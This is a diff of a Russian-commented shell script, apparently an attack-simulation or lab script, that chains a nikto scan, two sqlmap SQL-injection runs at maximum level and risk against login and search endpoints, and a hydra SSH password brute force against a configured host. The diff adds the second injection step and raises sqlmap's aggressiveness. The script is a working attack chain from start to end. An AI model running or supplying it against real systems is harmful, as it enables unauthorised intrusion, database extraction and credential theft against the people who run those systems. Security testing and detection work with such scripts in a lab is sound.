@@ -17,19 +17,24 @@ echo " Комбинированная атака: ${BASE_URL} и SSH :${TARGET_S
 echo "======================================================"
 
 echo
-echo "--- Шаг 1/3: сканирование путей и конфигурации (nikto) ---"
-perl nikto/program/nikto.pl -h "${BASE_URL}" -Tuning 1237b -maxtime 60s || true
+echo "--- Шаг 1/4: сканирование путей и конфигурации (nikto) ---"
+perl nikto/program/nikto.pl -h "${BASE_URL}" -Tuning 123 || true
 sleep 5
 
 echo
-echo "--- Шаг 2/3: SQL-инъекция в поиске (sqlmap) ---"
+echo "--- Шаг 2/4: SQL-инъекция (Boolean-based) ---"
 sqlmap -u "${BASE_URL}/api/login" \
-  --data="login=admin&password=123456" \
-  --batch --level=1 --risk=1 --technique=U --skip-heuristics --ignore-code=403,401 || true
+  --data="login=test&password=test" \
+  --flush-session --batch --level=3 --risk=3 --technique=B --skip-heuristics --ignore-code=403,401 || true
 sleep 5
 
 echo
-echo "--- Шаг 3/3: перебор пароля по SSH (hydra) ---"
+echo "--- Шаг 3/4: SQL-инъекция (UNION-based) ---"
+sqlmap -u "${BASE_URL}/api/search?login=test"\
+  --flush-session --batch --level=3 --risk=3 --technique=U --skip-heuristics --ignore-code=403,401 || true
+sleep 5
+
+echo "--- Шаг 4/4: перебор пароля по SSH (hydra) ---"
 hydra -l "${SSH_USER}" -P "${WORDLIST}" -t 4 -w 5 \
   "ssh://${TARGET_HOST}:${TARGET_SSH_PORT}" || true
 
